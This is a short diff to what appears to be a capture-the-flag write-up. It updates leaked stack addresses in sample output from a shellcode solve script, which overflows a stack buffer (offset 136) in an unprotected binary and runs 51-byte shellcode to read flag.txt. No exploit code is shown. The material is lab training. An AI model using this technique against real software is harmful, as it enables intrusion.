@@ -109,7 +109,7 @@ $ python3 solves/s03_shellcode.py
 protections: arch=amd64 RELRO=Partial canary=False NX=None PIE=False
     disassembly: 401218:	lea    rax,[rbp-0x80]  ->  buffer at rbp-0x80
     offset to return address: 136
-    leaked buffer address: 0x7fffdaa671c0
+    leaked buffer address: 0x7ffd79898cf0
 [*] Shellcode: open/read/write flag.txt to stdout (no shell needed), then exit
     shellcode length: 51
     program output: b'FLAG{your_code_on_their_stack}\n'
@@ -157,7 +157,7 @@ RELRO:      Partial RELRO
     PIE:        No PIE (0x400000)
     Stack:      Executable
 [*] shellcode: 51 bytes
-    Buffer is at 0x7ffda74a45c0
+    Buffer is at 0x7ffdbbb05580
 Send your payload: FLAG{your_code_on_their_stack}
 [+] FLAG: FLAG{your_code_on_their_stack}
 ```
